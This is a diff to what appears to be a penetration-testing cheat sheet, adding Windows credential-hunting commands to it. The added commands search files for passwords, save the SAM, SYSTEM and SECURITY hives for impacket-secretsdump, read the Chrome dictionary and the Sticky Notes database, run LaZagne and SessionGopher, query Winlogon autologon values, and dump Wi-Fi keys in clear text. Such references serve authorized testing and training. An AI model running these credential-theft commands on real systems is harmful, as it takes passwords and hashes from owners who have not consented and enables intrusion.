@@ -69,13 +69,37 @@ dir /s /b C:\unattend.xml C:\sysprep.xml C:\*unattend*.xml 2>nul
 
 # GPP cpassword in SYSVOL
 findstr /S /I cpassword \\DOMAIN\SYSVOL\*.xml
+findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml
 gpp-decrypt 'CPASSWORD_VALUE'
 
 # SAM dump (requires SYSTEM)
 reg save HKLM\SAM C:\Temp\SAM
 reg save HKLM\SYSTEM C:\Temp\SYSTEM
+reg save HKLM\SECURITY C:\Temp\SECURITY
 # From Kali: 
-impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# Dictionary Files - Chrome 
+gc 'C:\Users\<user>\AppData\Local\Google\Chrome\User Data\Default\Custom Dictionary.txt' | Select-String password
+
+# Sticky Notes 
+C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite
+# Copy plum.sqlite*
+strings plum.sqlite-***
+
+# LaZagne tool 
+.\lazagne.exe all 
+
+# SessionGopher as Current Uer 
+> Import-Module .\SessionGopher.ps1
+> Invoke-SessionGopher -Target $NAME 
+
+# Autologon with reg.exe 
+reg query "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+
+# WiFi Passwords 
+netsh wlan show profiles
+netsh wlan show profile name="PROFILE_NAME" key=clear
 ```
 
 ## 12.4 Credential Hunting — Linux
